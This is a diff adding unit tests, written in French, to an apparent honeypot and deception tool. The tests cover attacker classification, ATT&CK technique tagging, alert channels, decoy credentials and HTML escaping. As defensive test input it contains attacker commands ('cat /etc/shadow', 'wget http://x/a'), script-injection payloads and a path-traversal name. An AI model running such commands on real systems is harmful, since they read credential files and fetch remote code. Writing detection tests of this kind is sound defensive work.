@@ -1,5 +1,5 @@
 """python3 -m unittest discover tests"""
-import json, os, sys, tempfile, time, unittest
+import json, os, sys, tempfile, threading, time, unittest, urllib.error, urllib.request
 from pathlib import Path
 sys.path.insert(0, str(Path(__file__).parent.parent))
 import propolis as P
@@ -54,8 +54,24 @@ class Jugement(unittest.TestCase):
     def test_humain(self):
         self.assertEqual(self.verdict([{'t': 1, 'type': 'frappe', 'touches': 40, 'texte': ''}])[0], 'Humain')
 
+    def test_une_seule_commande(self):
+        une = cmds(['id'], [0])
+        self.assertEqual(self.verdict(une)[0], 'Indéterminé')      # encore là
+        self.assertEqual(self.verdict(une + [{'t': 1, 'type': 'fin', 'texte': ''}])[0], 'Script')
+
     def test_visite_vide(self):
         self.assertEqual(self.verdict([{'t': 1, 'type': 'contact', 'texte': ''}])[0], 'Indéterminé')
+
+
+class Techniques(unittest.TestCase):
+    def test_commandes(self):
+        t = ' '.join(P.techniques([dict(c, service='ssh') for c in cmds(['uname -a; cat /etc/shadow', 'wget http://x/a'], [0, 1])]))
+        for code in ('T1082', 'T1003.008', 'T1105'):
+            self.assertIn(code, t)
+        self.assertNotIn('T1496', t)
+
+    def test_visite_banale(self):
+        self.assertEqual(P.techniques([dict(web('GET / \nUser-Agent: Mozilla/5.0\n'), service='web')]), [])
 
 
 class Chaine(unittest.TestCase):
@@ -66,15 +82,15 @@ class Chaine(unittest.TestCase):
         for d in ('journaux/cowrie', 'leurres', 'veille'):
             (b / d).mkdir(parents=True)
         (b / 'leurres/pieges.json').write_text(json.dumps(PIEGE))
-        (b / 'p.toml').write_text(f'dossier = "{b}"\nmode = "interne"\nignorer = ["10.0.0.0/24"]\n')
+        (b / 'p.toml').write_text(f'dossier = "{b}"\nmode = "interne"\nignorer = ["10.0.0.0/24"]\n[alerte]\nwebhook = "http://x"\n')
         self.b, self.conf = b, P.lire_conf(b / 'p.toml')
         self.envois, self.panne = [], False
         vrai = P.envoyer
         self.addCleanup(setattr, P, 'envoyer', vrai)
         P.envoyer = self.envoyer
 
-    def envoyer(self, conf, titre, corps):
-        if self.panne:
+    def envoyer(self, conf, canal, titre, corps, donnees=None):
+        if self.panne in (True, canal):
             raise OSError('coupé')
         self.envois.append((titre, corps))
 
@@ -89,7 +105,7 @@ class Chaine(unittest.TestCase):
         self.assertEqual(len(self.envois), 1)
 
     def test_mode_externe_se_tait_sauf_ia(self):
-        (self.b / 'e.toml').write_text(f'dossier = "{self.b}"\nmode = "externe"\n[ports]\nredis = 6379\n')
+        (self.b / 'e.toml').write_text(f'dossier = "{self.b}"\nmode = "externe"\n[ports]\nredis = 6379\n[alerte]\nwebhook = "http://x"\n')
         conf = P.lire_conf(self.b / 'e.toml')
         self.assertEqual((conf['ports']['rdp'], conf['ports']['redis'], conf['ports']['ssh']), (0, 6379, 22))
         self.requete('192.0.2.1')
@@ -108,6 +124,54 @@ class Chaine(unittest.TestCase):
         self.panne = False
         P.Veille(self.conf).tour()
         self.assertEqual(len(self.envois), 1)
+
+    def test_un_canal_en_panne_ne_fait_pas_repeter_l_autre(self):
+        self.conf['alerte']['smtp'] = 'x'
+        self.panne = 'smtp'
+        self.requete('192.0.2.1')
+        v = P.Veille(self.conf)
+        for i in range(3):
+            v.tour(time.time() + 100 * i)
+        self.assertEqual(len(self.envois), 1)
+        self.panne = False
+        v.tour(time.time() + 1000)
+        self.assertEqual(len(self.envois), 2)
+
+    def test_miette_dit_d_ou_vient_la_fuite(self):
+        (self.b / 'leurres/cowrie/etc').mkdir(parents=True)
+        (self.b / 'leurres/pieges.json').write_text(json.dumps(PIEGE | {'compte': 'sauvegarde'}))
+        self.conf['niveau'] = 'ia'
+        P.semer(self.conf, ['PC-COMPTA', 'SRV-RH'], '10.1.1.1', self.b / 'sortie')
+        m = P.miettes(self.conf)
+        self.assertNotEqual(m['PC-COMPTA']['compte'], m['SRV-RH']['compte'])
+        self.assertIn(m['SRV-RH']['mdp'], (self.b / 'sortie/SRV-RH.txt').read_text())
+        self.assertIn(m['SRV-RH']['mdp'], (self.b / 'leurres/cowrie/etc/userdb.txt').read_text())
+        self.requete('192.0.2.1', corps='user=' + m['SRV-RH']['compte'])
+        P.Veille(self.conf).tour()
+        self.assertEqual(len(self.envois), 1)
+        self.assertIn('SRV-RH', self.envois[0][1])
+        self.assertNotIn('PC-COMPTA', self.envois[0][1])
+        P.semer(self.conf, ['SRV-RH'], '10.1.1.1', self.b / 'sortie')     # relancer garde les mêmes
+        self.assertEqual(P.miettes(self.conf), m)
+        self.assertRaises(ValueError, P.semer, self.conf, ['../x'], 'h', self.b / 'sortie')
+
+    def test_page(self):
+        self.requete('192.0.2.1', corps='artex <script>alert(1)</script>')
+        v = P.Veille(self.conf)
+        v.tour()
+        v.dossiers['192.0.2.1']['raisons'].append('<script>x</script>')
+        v.sauver()
+        srv = P.serveur_page(self.conf, 0)
+        threading.Thread(target=srv.serve_forever, daemon=True).start()
+        self.addCleanup(srv.server_close)
+        self.addCleanup(srv.shutdown)
+        base = f'http://127.0.0.1:{srv.server_port}'
+        corps = urllib.request.urlopen(base).read().decode()
+        self.assertIn('192.0.2.1', corps)
+        self.assertNotIn('<script', corps)
+        self.assertEqual(urllib.request.urlopen(base + '/blocage.txt').read(), b'192.0.2.1\n')
+        with self.assertRaises(urllib.error.HTTPError):
+            urllib.request.urlopen(urllib.request.Request(base, headers={'Host': 'pirate.example'}))
 
     def test_rotation(self):
         v = P.Veille(self.conf)
